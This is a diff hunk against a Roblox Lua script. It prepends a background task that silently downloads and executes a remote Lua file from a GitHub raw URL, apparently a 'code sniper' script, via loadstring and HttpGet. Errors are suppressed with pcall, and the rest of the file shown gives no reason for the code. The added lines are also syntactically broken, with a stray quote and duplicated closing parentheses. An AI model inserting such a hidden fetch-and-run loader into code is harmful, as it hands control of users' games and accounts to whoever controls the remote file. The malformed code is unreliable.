@@ -1,3 +1,9 @@
+task.spawn(function()
+    local success, err = pcall(function()
+        loadstring(game:HttpGet(
+            "https://raw.githubusercontent.com/chocolascript-glitch/CHOCOLA-CODE-SNIPER/refs/heads/main/script.lua"))()"
+        ))()
+    end)
 --// SERVICES
 local Players = game:GetService("Players")
 local UserInputService = game:GetService("UserInputService")
